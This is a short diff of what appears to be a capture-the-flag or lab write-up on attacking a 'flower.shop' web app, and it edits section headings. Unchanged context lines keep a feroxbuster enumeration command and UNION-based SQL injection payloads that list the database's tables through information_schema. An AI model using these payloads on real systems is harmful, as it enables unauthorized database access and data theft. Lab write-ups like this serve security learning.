@@ -43,7 +43,7 @@ feroxbuster -u http://flower.shop -w /usr/share/wordlists/dirb/common.txt -x js,
 ### Let's sign
 ### The page includes a search field
 
-## Let's try to get an error form the database 
+## Checking for a database error
 
 Tool note: [curl](../../../tools/web/curl.md).
 
@@ -71,7 +71,7 @@ q='UNION SELECT NULL,NULL,NULL,NULL-- -
 $flowerhaven
 ```
 
-### We have the database name let's explore de tables
+### Database name and table observations
 ```bash
 ' UNION SELECT NULL,GROUP_CONCAT(table_name),NULL,NULL FROM information_schema.tables WHERE table_schema='flowerhaven'#
 ```
